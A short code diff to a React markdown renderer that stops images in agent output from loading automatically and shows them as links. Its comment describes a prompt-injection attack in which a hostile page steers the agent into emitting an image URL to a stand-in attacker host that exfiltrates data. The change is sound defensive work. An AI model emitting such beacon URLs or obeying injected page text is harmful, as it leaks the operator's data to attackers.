@@ -18,6 +18,14 @@ const components: Components = {
   a: ({ node, ...p }) => (
     <a className="text-primary underline underline-offset-2" target="_blank" rel="noreferrer" {...p} />
   ),
+  // Never auto-load images: markdown here is agent output, which a prompt-injected
+  // target page can steer into `![](https://attacker/?d=…)` — a beacon/exfil URL the
+  // operator's browser would fetch on view. Show it as a link instead.
+  img: ({ node, src, alt }) => (
+    <a className="text-primary underline underline-offset-2" href={typeof src === "string" ? src : undefined} target="_blank" rel="noreferrer">
+      [image: {alt || (typeof src === "string" ? src : "")}]
+    </a>
+  ),
   hr: () => <hr className="my-2 border-border" />,
   blockquote: ({ node, ...p }) => (
     <blockquote className="my-1 border-l-2 border-border pl-2.5 text-muted-foreground" {...p} />
